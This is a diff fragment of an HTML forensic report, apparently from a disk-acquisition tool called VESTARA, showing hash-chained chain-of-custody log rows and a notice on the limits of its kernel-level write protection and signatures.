+          <td><code>2026-11-15T17:38:31.868702Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>a27f0f4cd5c68af9...</code></td>
+          <td><code>a6701fe41ed2b794...</code></td>
+        </tr>
+        
+        <tr>
+          <td>13</td>
+          <td><code>2026-11-15T17:38:31.869788Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>a6701fe41ed2b794...</code></td>
+          <td><code>c410bc85352a01fb...</code></td>
+        </tr>
+        
+        <tr>
+          <td>14</td>
+          <td><code>2026-11-15T17:38:31.869788Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>c410bc85352a01fb...</code></td>
+          <td><code>cfed4e5272c2882c...</code></td>
+        </tr>
+        
+        <tr>
+          <td>15</td>
+          <td><code>2026-11-15T17:38:31.957513Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>CORRELATION_COMPLETED</code></td>
+          <td><code>cfed4e5272c2882c...</code></td>
+          <td><code>05a0a95d543a0346...</code></td>
+        </tr>
+        
+        <tr>
+          <td>16</td>
+          <td><code>2026-11-15T17:38:31.972287Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>REPORT_EXPORTED</code></td>
+          <td><code>05a0a95d543a0346...</code></td>
+          <td><code>77ea62400a54f294...</code></td>
+        </tr>
+        </tbody>
+  </table>
+
+  <h2>6. Technical Scope &amp; Limitations Notice</h2>
+  <div class="card limitation">
+    <p><strong>Software Write-Protection Scope:</strong> VESTARA's custom Linux 6.12.117-vestara kernel patch enforces irreversible block-layer read-only protection (<code>GD_EVIDENCE_PROTECTED</code>) and rejects destructive block ioctls inside the running kernel. However, kernel-level software write blocking is <strong>not</strong> a substitute for a NIST CFTT-validated physical hardware write blocker against controller firmware or bus-level DMA faults.</p>
+    <p><strong>Custody &amp; Signatures:</strong> Hash chains and Ed25519 signatures guarantee mathematical tamper-evidence from the moment of acquisition onward, not legal admissibility by themselves.</p>
+  </div>
+</body>
+</html>
